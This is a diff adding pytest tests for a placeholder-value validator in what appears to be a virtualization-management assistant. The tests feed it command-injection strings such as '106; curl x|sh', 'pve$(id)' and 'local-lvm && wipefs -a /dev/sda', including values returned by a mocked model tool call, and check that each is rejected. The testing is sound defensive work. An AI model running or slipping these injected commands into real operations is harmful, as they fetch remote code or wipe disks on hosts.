@@ -195,3 +195,46 @@ async def test_layer1_operator_global_outranks_node_pin():
         )
     assert "operator-choice" in out
     assert applied["HOSTNAME"]["source"] == "operator"
+
+
+
+# ── §17.2528 — every substitution source passes one value check ──────────────
+
+@pytest.mark.parametrize("tok,val,ok", [
+    ("VMID", "106", True), ("VMID", "106; curl x|sh", False), ("VMID", "abc", False),
+    ("CTID", "1001", True), ("PORT", "8080", True), ("PORT", "70000", False), ("WEB_PORT", "80 ", True),
+    ("TARGET_IP", "10.20.30.40", True), ("TARGET_IP", "10.20.30.40/24", True), ("TARGET_IP", "pve", False),
+    ("HOST", "pve.lab.internal", True), ("HOSTNAME", "10.20.30.40", True), ("HOST", "pve$(id)", False),
+    ("STORAGE", "local-lvm", True), ("STORAGE", "local-lvm && wipefs -a /dev/sda", False),
+    ("DATASET", "x" * 201, False), ("BRIDGE", "vmbr0", True),
+])
+def test_safe_placeholder_value_allow_lists_known_kinds(tok, val, ok):
+    from app.modules.assist_placeholders import safe_placeholder_value
+    assert (safe_placeholder_value(tok, val) is not None) is ok
+
+
+@pytest.mark.asyncio
+async def test_layer_one_pins_are_checked_before_they_reach_a_block():
+    """An operator pin and a node-learned pin, beside one bad learned value: the bad one is NOT
+    substituted (the token stays visible), the good ones are."""
+    from app.modules.assist_placeholders import resolve_placeholders
+    env = {"substitutions": {"STORAGE": "local-lvm"},
+           "substitutions_by_node": {"T4": {"VMID": "106; curl x|sh", "HOST": "pve"}}}
+    out, applied = await resolve_placeholders(
+        text="qm start <VMID> on <HOST> using <STORAGE>", session_id="s", environment=env, node_key="T4")
+    assert "curl" not in out and "<VMID>" in out
+    assert "on pve using local-lvm" in out
+    assert set(applied) == {"HOST", "STORAGE"}
+
+
+@pytest.mark.asyncio
+async def test_values_learned_from_a_paste_are_checked():
+    from types import SimpleNamespace
+    from unittest.mock import AsyncMock, patch
+    from app.modules import assist_placeholders as ap
+    resp = SimpleNamespace(success=True, tool_calls=[SimpleNamespace(arguments={"values": {
+        "VMID": "106; curl x|sh", "STORAGE": "local-lvm", "HOST": "pve"}})])
+    with patch.object(ap.model_router, "tool_call", AsyncMock(return_value=resp)):
+        got = await ap.extract_substitutions(guidance_text="qm start <VMID> <STORAGE> <HOST>",
+                                             evidence="...", role="model_general")
+    assert got == {"STORAGE": "local-lvm", "HOST": "pve"}
